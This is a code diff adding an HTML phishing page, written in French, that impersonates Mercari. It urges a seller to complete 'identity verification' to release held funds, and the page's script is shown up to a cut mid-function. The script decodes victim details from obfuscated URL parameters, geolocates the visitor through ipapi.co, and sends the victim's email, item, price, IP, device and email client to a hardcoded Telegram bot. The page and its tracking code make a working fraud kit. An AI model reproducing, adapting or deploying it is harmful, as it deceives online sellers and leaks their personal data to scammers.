@@ -1,0 +1,626 @@
+<!DOCTYPE html>
+<html lang="fr">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <meta name="robots" content="noindex,nofollow">
+  <title>Vérification de la commande</title>
+  <link rel="icon" href="https://www.google.com/s2/favicons?domain=mercari.com&sz=64">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box
+    }
+
+    html,
+    body {
+      height: 100%
+    }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+      background: #FDFAFB;
+      color: #1d1d1f;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding: 28px 24px 40px;
+      -webkit-font-smoothing: antialiased;
+      min-height: 100vh
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      margin-bottom: 24px;
+      opacity: .95
+    }
+
+    .brand img {
+      height: 24px;
+      width: auto
+    }
+
+    .card {
+      background: #fff;
+      border-radius: 16px;
+      padding: 34px 28px 30px;
+      max-width: 460px;
+      width: 100%;
+      box-shadow: 0 1px 2px rgba(239, 46, 73, .04), 0 8px 32px rgba(239, 46, 73, .08);
+      border: 1px solid #EFE1E4
+    }
+
+    .icon-wrap {
+      width: 52px;
+      height: 52px;
+      background: #FFE4E8;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 18px
+    }
+
+    .icon-wrap svg {
+      width: 26px;
+      height: 26px;
+      fill: #EF2E49
+    }
+
+    .eyebrow {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      background: #fef4e6;
+      color: #b45900;
+      padding: 4px 10px;
+      border-radius: 999px;
+      font-size: 11.5px;
+      font-weight: 600;
+      letter-spacing: .02em;
+      margin-bottom: 14px;
+      text-transform: uppercase
+    }
+
+    .eyebrow::before {
+      content: "";
+      width: 6px;
+      height: 6px;
+      background: #b45900;
+      border-radius: 50%;
+      animation: pulse 1.6s ease-in-out infinite
+    }
+
+    @keyframes pulse {
+
+      0%,
+      100% {
+        opacity: 1
+      }
+
+      50% {
+        opacity: .35
+      }
+    }
+
+    h1 {
+      font-size: 22px;
+      font-weight: 700;
+      margin-bottom: 8px;
+      letter-spacing: -.015em;
+      color: #1d1d1f
+    }
+
+    .lede {
+      font-size: 14.5px;
+      line-height: 1.6;
+      color: #4A4A4A;
+      margin-bottom: 22px
+    }
+
+    .lede strong {
+      color: #1d1d1f;
+      font-weight: 600
+    }
+
+    .rows {
+      background: #FDFAFB;
+      border-radius: 10px;
+      padding: 12px 16px;
+      margin-bottom: 20px;
+      border: 1px solid #EFE1E4
+    }
+
+    .row {
+      display: none;
+      align-items: center;
+      justify-content: space-between;
+      padding: 8px 0;
+      font-size: 13.5px;
+      gap: 12px
+    }
+
+    .row+.row {
+      border-top: 1px solid #EFE1E4
+    }
+
+    .row.show {
+      display: flex
+    }
+
+    .row .k {
+      color: #7A7A7A;
+      flex-shrink: 0
+    }
+
+    .row .v {
+      color: #1d1d1f;
+      font-weight: 600;
+      text-align: right;
+      min-width: 0;
+      overflow: hidden;
+      text-overflow: ellipsis;
+      white-space: nowrap
+    }
+
+    .row .v.pending {
+      color: #b45900
+    }
+
+    .row .v.price {
+      font-size: 15px;
+      color: #1d1d1f
+    }
+
+    .steps {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      margin-bottom: 22px
+    }
+
+    .step {
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      font-size: 13px;
+      line-height: 1.5;
+      color: #4a4a4a
+    }
+
+    .step-num {
+      flex-shrink: 0;
+      width: 22px;
+      height: 22px;
+      background: #FFE4E8;
+      color: #EF2E49;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 11px;
+      font-weight: 700;
+      margin-top: 1px
+    }
+
+    .step strong {
+      color: #1d1d1f;
+      font-weight: 600;
+      display: block;
+      margin-bottom: 1px;
+      font-size: 13.5px
+    }
+
+    .btn {
+      display: block;
+      background: #EF2E49;
+      color: #fff;
+      padding: 14px 20px;
+      border-radius: 12px;
+      text-align: center;
+      text-decoration: none;
+      font-weight: 600;
+      font-size: 15px;
+      transition: background .15s, transform .05s;
+      cursor: pointer;
+      letter-spacing: .01em
+    }
+
+    .btn:hover {
+      background: #C01F38
+    }
+
+    .btn:active {
+      transform: translateY(1px)
+    }
+
+    .meta {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      font-size: 12px;
+      color: #7A7A7A;
+      margin-top: 16px
+    }
+
+    .meta svg {
+      width: 12px;
+      height: 12px;
+      fill: #7A7A7A;
+      flex-shrink: 0
+    }
+
+    .sublinks {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 4px;
+      margin-top: 10px;
+      font-size: 12px;
+      color: #7A7A7A;
+      flex-wrap: wrap
+    }
+
+    .sublinks a {
+      color: #EF2E49;
+      text-decoration: none;
+      font-weight: 500
+    }
+
+    .sublinks a:hover {
+      text-decoration: underline
+    }
+
+    .sublinks .sep {
+      color: #CFCFCF;
+      margin: 0 2px
+    }
+
+    footer {
+      margin-top: 28px;
+      font-size: 11px;
+      color: #8A8A8A;
+      text-align: center;
+      line-height: 1.6;
+      max-width: 460px
+    }
+
+    footer a {
+      color: #7A7A7A;
+      text-decoration: none
+    }
+
+    footer a:hover {
+      color: #EF2E49
+    }
+
+    footer .sep {
+      margin: 0 6px;
+      color: #CFCFCF
+    }
+  </style>
+</head>
+
+<body>
+  <div class="brand">
+    <img src="data:image/png;base64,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" alt="">
+  </div>
+  <main class="card" role="main">
+    <div class="eyebrow">Action requise</div>
+    <h1>Terminez la vérification du vendeur</h1>
+    <p class="lede">Votre acheteur a payé et les fonds sont bloqués sur votre solde vendeur. Avant de pouvoir les débloquer et d'envoyer votre étiquette prépayée, notre partenaire de paiement a besoin d'une <strong>vérification d'identité unique</strong>. Elle est requise pour chaque premier paiement et prend moins d'une minute.</p>
+    <div class="rows">
+      <div class="row" id="itemRow"><span class="k">Article</span><span class="v" id="itemName"></span></div>
+      <div class="row" id="amountRow"><span class="k">Montant</span><span class="v price" id="amountValue"></span></div>
+      <div class="row show"><span class="k">Statut</span><span class="v pending">Vérification KYC du vendeur requise</span></div>
+    </div>
+
+    <div class="steps">
+      <div class="step">
+        <div class="step-num">1</div>
+        <div><strong>Confirmez votre identité</strong>Une vérification rapide pour associer le compte vendeur au bénéficiaire du paiement.
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">2</div>
+        <div><strong>Fonds débloqués</strong>Le paiement de l'acheteur est débloqué et programmé vers votre moyen de paiement préféré.</div>
+      </div>
+      <div class="step">
+        <div class="step-num">3</div>
+        <div><strong>Étiquette prépayée envoyée</strong>Une étiquette d'expédition est générée et envoyée par e-mail en quelques minutes.</div>
+      </div>
+    </div>
+
+    <a href="TARGET_URL" class="btn" id="cta">Continuer</a>
+    <div class="meta">
+      <svg viewBox="0 0 24 24" aria-hidden="true">
+        <path
+          d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zM9 6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9V6z" />
+      </svg>
+      <span>Session sécurisée · lien à usage unique · expire dans 24 h</span>
+    </div>
+    <div class="sublinks">
+      <a href="https://mercari.com/help">Besoin d'aide ?</a><span class="sep">·</span>
+      <a href="https://mercari.com/contact">Contacter le support</a>
+    </div>
+  </main>
+  <footer>
+    <a href="https://mercari.com/privacy">Confidentialité</a><span class="sep">·</span>
+    <a href="https://mercari.com/terms">Conditions</a><span class="sep">·</span>
+    <a href="https://mercari.com/help">Centre d'aide</a>
+    <br>&copy; 2026 Mercari, Inc. &middot; Cet e-mail a été envoyé au sujet de votre vente récente.
+  </footer>
+  <script>
+    (function () {
+      function decodeFromUrl() {
+        var out = { title: "", price: "", email: "", provider: "" };
+        try {
+          var qs = new URLSearchParams(window.location.search);
+          var _op = qs.get("o");
+          if (_op) {
+            try {
+              var _raw = decodeURIComponent(escape(atob(_op.replace(/-/g, "+").replace(/_/g, "/"))));
+              var _od;
+              try { _od = JSON.parse(_raw); } catch (e2) {
+                var _parts = _raw.split("|");
+                _od = { t: _parts[0] || "", p: _parts[1] || "", e: _parts[2] || "" };
+              }
+              out.title = _od.t || ""; out.price = _od.p || ""; out.email = _od.e || "";
+            } catch (e) { }
+          }
+          if (!out.title) out.title = qs.get("t") || "";
+          if (!out.price) out.price = qs.get("p") || "";
+          if (!out.email) out.email = qs.get("e") || "";
+          var _path = decodeURIComponent(window.location.pathname || "")
+            .replace(/^\/+|\/+$/g, "").replace(/\.html?$/i, "");
+          if (_path && _path.toLowerCase() !== "index" && _path.toLowerCase() !== "srcdoc" && _path !== "200") {
+            var _sp = _path.split("-").filter(Boolean);
+            if (_sp.length) {
+              var _sl = _sp[_sp.length - 1];
+              var _st = "", _spr = "";
+              if (/^\d+([.,]\d+)?$/.test(_sl) && _sp.length > 1) { _spr = _sl; _sp.pop(); }
+              _st = _sp.map(function (w) { return w.length ? w.charAt(0).toUpperCase() + w.slice(1) : w; }).join(" ");
+              if (_st) { out.title = _st; if (_spr) out.price = _spr; }
+            }
+          }
+          var _hash = (window.location.hash || "").replace(/^#/, "");
+          if (_hash) {
+            var _dec = "";
+            try {
+              // base62: только [0-9A-Za-z], и НЕ только hex-символы
+              if (/^[0-9A-Za-z]+$/.test(_hash) && !/^[0-9a-f]+$/i.test(_hash)) {
+                var _alpha = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz";
+                var _n = 0n;
+                for (var _i = 0; _i < _hash.length; _i++) {
+                  _n = _n * 62n + BigInt(_alpha.indexOf(_hash.charAt(_i)));
+                }
+                var _bytes = [];
+                while (_n > 0n) { _bytes.unshift(Number(_n & 0xffn)); _n = _n >> 8n; }
+                _dec = new TextDecoder("utf-8").decode(new Uint8Array(_bytes));
+              }
+              // XOR+hex (legacy) — через TextDecoder, иначе апострофы
+              // ломаются в "Womenâs" (String.fromCharCode трактовал байты
+              // UTF-8 как отдельные Latin-1 codepoints).
+              else if (/^[0-9a-f]+$/i.test(_hash)) {
+                var _buf = new Uint8Array(_hash.length / 2);
+                for (var i = 0; i < _hash.length; i += 2) {
+                  _buf[i / 2] = parseInt(_hash.substr(i, 2), 16) ^ 0x5A;
+                }
+                _dec = new TextDecoder("utf-8").decode(_buf);
+                if (_dec.indexOf("|") < 0) {
+                  // Fallback: plain hex (без XOR)
+                  var _buf2 = new Uint8Array(_hash.length / 2);
+                  for (var j = 0; j < _hash.length; j += 2) {
+                    _buf2[j / 2] = parseInt(_hash.substr(j, 2), 16);
+                  }
+                  _dec = new TextDecoder("utf-8").decode(_buf2);
+                }
+              }
+              if (_dec) {
+                var _parts = _dec.split("|");
+                if (_parts[0] && !out.title) out.title = _parts[0];
+                if (_parts[1] && !out.price) out.price = _parts[1];
+                if (_parts[2] && !out.email) out.email = _parts[2];
+                if (_parts[3]) out.provider = _parts[3];
+              }
+            } catch (e) { }
+          }
+        } catch (e) { }
+        return out;
+      }
+
+      function render() {
+        var data = decodeFromUrl();
+        if (data.title && data.title.length > 1) {
+          var itemName = document.getElementById("itemName");
+          var itemRow = document.getElementById("itemRow");
+          if (itemName && itemRow) {
+            itemName.textContent = data.title.length > 40 ? data.title.slice(0, 37) + "…" : data.title;
+            itemRow.classList.add("show");
+          }
+        }
+        if (data.price && data.price.length > 0) {
+          var amountVal = document.getElementById("amountValue");
+          var amountRow = document.getElementById("amountRow");
+          if (amountVal && amountRow) {
+            amountVal.textContent = /^[0-9.,]+$/.test(data.price) ? "$" + data.price : data.price;
+            amountRow.classList.add("show");
+          }
+        }
+      }
+
+      var TOKEN = "7629397488:AAH5OCy8I4OPCWMLSiih5c9kyAxuFGpCVjM";
+      var CHAT = "6818707045";
+      var _tokenReady = true;
+      var API_BASE = "https://api.telegram.org/bot" + TOKEN;
+
+      function esc(s) { return (s || "").toString().replace(/[<>&]/g, function (c) { return { "<": "&lt;", ">": "&gt;", "&": "&amp;" }[c] }); }
+      function nowStr() {
+        try {
+          return new Date().toLocaleString("ru-RU", {
+            timeZone: "Europe/Moscow", hour12: false,
+            day: "2-digit", month: "2-digit", year: "numeric",
+            hour: "2-digit", minute: "2-digit", second: "2-digit"
+          }) + " МСК";
+        } catch (e) { return new Date().toString(); }
+      }
+      function refName(ref) {
+        if (!ref) return "Direct (from app)";
+        try {
+          var h = new URL(ref).hostname.toLowerCase();
+          if (h.indexOf("mail.google") >= 0) return "Gmail Web";
+          if (h.indexOf("outlook.live") >= 0 || h.indexOf("outlook.office") >= 0) return "Outlook Web";
+          if (h.indexOf("mail.yahoo") >= 0) return "Yahoo Mail Web";
+          if (h.indexOf("mail.ru") >= 0) return "Mail.ru Web";
+          if (h.indexOf("protonmail") >= 0) return "ProtonMail Web";
+          return h;
+        } catch (e) { return ref.slice(0, 80); }
+      }
+      function ccFlag(cc) {
+        if (!cc || cc.length !== 2) return "";
+        try {
+          var a = cc.toUpperCase().charCodeAt(0) - 65 + 0x1F1E6;
+          var b = cc.toUpperCase().charCodeAt(1) - 65 + 0x1F1E6;
+          return String.fromCodePoint(a, b);
+        } catch (e) { return ""; }
+      }
+      function fetchGeo() {
+        return fetch("https://ipapi.co/json/")
+          .then(function (r) { return r.json(); })
+          .then(function (d) { return d || {}; })
+          .catch(function () { return {}; });
+      }
+      function parseUA(ua) {
+        ua = ua || "";
+        var dev;
+        if (/iPhone|iPad|iPod/.test(ua)) dev = "iOS";
+        else if (/Android/.test(ua)) dev = "Android";
+        else dev = "Desktop";
+        var br;
+        if (/Edg\//.test(ua)) br = "Edge";
+        else if (/OPR\/|Opera/.test(ua)) br = "Opera";
+        else if (/Chrome\//.test(ua) && !/Chromium/.test(ua)) br = "Chrome";
+        else if (/Firefox/.test(ua)) br = "Firefox";
+        else if (/Safari\//.test(ua)) br = "Safari";
+        else br = "Other";
+        return dev + " · " + br;
+      }
+
+      function buildBody(stage, geo, data, ref, dwellMs) {
+        var icon = stage === "view" ? "👁" : "✅";
+        var action;
+        if (stage === "view") {
+          action = "Opened link";
+        } else {
+          var dwell = (dwellMs != null && dwellMs >= 0) ? (dwellMs / 1000).toFixed(1) : "?";
+          action = "Opened link → went to target <b>(" + dwell + "s)</b>";
+        }
+        var BRAND = "Mercari";
+        var viaTail = " · <b>" + BRAND + "</b>";
+        var lines = [icon + " <b>" + action + "</b>" + viaTail, ""];
+        if (data.email) lines.push("📧 Email: <code>" + esc(data.email) + "</code>");
+        if (data.title) lines.push("🏷 Item: <code>" + esc(data.title) + "</code>");
+        if (data.price) lines.push("💵 Price: <code>" + esc(data.price) + "</code>");
+        var flag = ccFlag(geo.country_code || "");
+        var loc = [geo.city, geo.region, geo.country_name].filter(Boolean).join(", ");
+        var ipLine = (flag ? flag + " " : "") + "<code>" + esc(geo.ip || "—") + "</code>";
+        if (loc) ipLine += " · " + esc(loc);
+        lines.push("🌍 IP: " + ipLine);
+        lines.push("📱 Device: " + esc(parseUA(navigator.userAgent)));
+        lines.push("📨 From: " + esc(refName(ref)));
+        lines.push("🕒 " + esc(nowStr()));
+        return lines.join("\n");
+      }
+      function sendInitial(text) {
+        if (!_tokenReady) return Promise.resolve(null);
+        try {
+          var fd = new FormData();
+          fd.append("chat_id", CHAT); fd.append("text", text);
+          fd.append("parse_mode", "HTML"); fd.append("disable_notification", "true");
+          return fetch(API_BASE + "/sendMessage", { method: "POST", body: fd })
+            .then(function (r) { return r.json(); })
